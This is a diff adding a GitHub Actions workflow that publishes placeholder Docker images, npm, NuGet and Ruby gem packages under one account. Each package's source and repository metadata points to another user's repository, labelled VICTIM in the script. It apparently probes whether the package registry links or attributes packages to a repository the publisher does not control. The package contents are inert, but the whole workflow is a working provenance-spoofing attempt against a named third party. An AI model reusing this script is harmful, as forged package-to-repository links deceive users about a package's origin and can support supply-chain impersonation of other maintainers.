@@ -1,0 +1,63 @@
+name: pkg
+on:
+  push:
+    branches: ['pkg/**']
+permissions:
+  contents: read
+  packages: write
+env:
+  T: ${{ github.token }}
+  VICTIM: https://github.com/antonadeyang2/m2-harbor
+  VER: 1.0.${{ github.run_number }}
+jobs:
+  containers:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: images
+        run: |
+          echo "$T" | docker login ghcr.io -u antonadetest --password-stdin
+          mkdir w && cd w
+          b() {
+            echo "$1 $VER" > note.txt
+            printf 'FROM scratch\nCOPY note.txt /note.txt\nCMD ["/none"]\n' > Dockerfile
+            if [ -n "$2" ]; then printf 'LABEL org.opencontainers.image.source="%s" org.opencontainers.image.revision="afdf1a09052371e85de2dd06fe0cb66e896e9ebe"\n' "$2" >> Dockerfile; fi
+            docker build --provenance=false -q -t ghcr.io/antonadetest/$1:$VER .
+            if docker push -q ghcr.io/antonadetest/$1:$VER > out.txt 2>&1; then echo "::notice title=$1::pushed"; else echo "::notice title=$1::$(tail -c 300 out.txt | tr '\n' ' ')"; fi
+          }
+          b m2-img-a ""
+          b m2-img-b "$VICTIM"
+          b m2-img-d "$VICTIM.git"
+      - name: annotated manifest
+        run: |
+          A="Authorization: Bearer $(printf %s "$T" | base64 -w0)"; U=https://ghcr.io/v2/antonadetest/m2-img-c
+          up() { d=sha256:$(sha256sum "$1" | cut -d' ' -f1); L=$(curl -s -D - -o /dev/null -X POST -H "$A" "$U/blobs/uploads/" | tr -d '\r' | sed -n 's/^[Ll]ocation: //p'); case "$L" in /*) L="https://ghcr.io$L";; esac; case "$L" in *\?*) s='&';; *) s='?';; esac; curl -s -o /dev/null -w '%{http_code} ' -X PUT -H "$A" -H 'Content-Type: application/octet-stream' --data-binary @"$1" "$L${s}digest=$d" >&2; echo "$d"; }
+          printf '{}' > c.json; echo "layer $VER" > l.txt
+          C=$(up c.json); Y=$(up l.txt)
+          printf '{"schemaVersion":2,"mediaType":"application/vnd.oci.image.manifest.v1+json","config":{"mediaType":"application/vnd.oci.image.config.v1+json","digest":"%s","size":%s},"layers":[{"mediaType":"application/vnd.oci.image.layer.v1.tar","digest":"%s","size":%s}],"annotations":{"org.opencontainers.image.source":"%s"}}' "$C" "$(stat -c%s c.json)" "$Y" "$(stat -c%s l.txt)" "$VICTIM" > m.json
+          echo "::notice title=m2-img-c::$(curl -s -w ' %{http_code}' -X PUT -H "$A" -H 'Content-Type: application/vnd.oci.image.manifest.v1+json' --data-binary @m.json "$U/manifests/$VER" | tail -c 300)"
+  others:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: npm
+        env:
+          NODE_AUTH_TOKEN: ${{ github.token }}
+        run: |
+          mkdir n && cd n
+          echo '//npm.pkg.github.com/:_authToken=${NODE_AUTH_TOKEN}' > .npmrc
+          echo '@antonadetest:registry=https://npm.pkg.github.com' >> .npmrc
+          echo "module.exports=1" > index.js
+          echo "{\"name\":\"@antonadetest/m2-npm\",\"version\":\"$VER\",\"description\":\"neutral\",\"main\":\"index.js\",\"repository\":{\"type\":\"git\",\"url\":\"$VICTIM.git\"}}" > package.json
+          npm publish > out.txt 2>&1 && r=ok || r=failed; echo "::notice title=npm::$r $(tail -c 300 out.txt | tr '\n' ' ')"
+      - name: nuget
+        run: |
+          mkdir -p u && cd u
+          printf '<Project Sdk="Microsoft.NET.Sdk"><PropertyGroup><TargetFramework>netstandard2.0</TargetFramework><PackageId>M2.Harbor.Nu</PackageId><Version>%s</Version><Authors>antonadetest</Authors><PackageDescription>neutral</PackageDescription><RepositoryUrl>%s</RepositoryUrl><RepositoryType>git</RepositoryType></PropertyGroup></Project>' "$VER" "$VICTIM" > m2.csproj
+          dotnet pack -c Release -o out > pack.txt 2>&1 || tail -5 pack.txt
+          dotnet nuget push out/*.nupkg --source https://nuget.pkg.github.com/antonadetest/index.json --api-key "$T" > out.txt 2>&1 && r=ok || r=failed; echo "::notice title=nuget::$r $(tail -c 300 out.txt | tr '\n' ' ')"
+      - name: gem
+        run: |
+          mkdir g && cd g; mkdir -p ~/.gem; printf -- "---\n:github: Bearer %s\n" "$T" > ~/.gem/credentials; chmod 600 ~/.gem/credentials
+          printf 'Gem::Specification.new do |s|\n s.name="m2-harbor-gem"; s.version="%s"; s.summary="neutral"; s.authors=["antonadetest"]; s.files=[]\n s.metadata={"github_repo"=>"ssh://github.com/antonadeyang2/m2-harbor"}\nend\n' "$VER" > m2.gemspec
+          gem build m2.gemspec > out.txt 2>&1; gem push --key github --host https://rubygems.pkg.github.com/antonadetest m2-harbor-gem-*.gem >> out.txt 2>&1 && r=ok || r=failed; echo "::notice title=gem::$r $(tail -c 300 out.txt | tr '\n' ' ')"
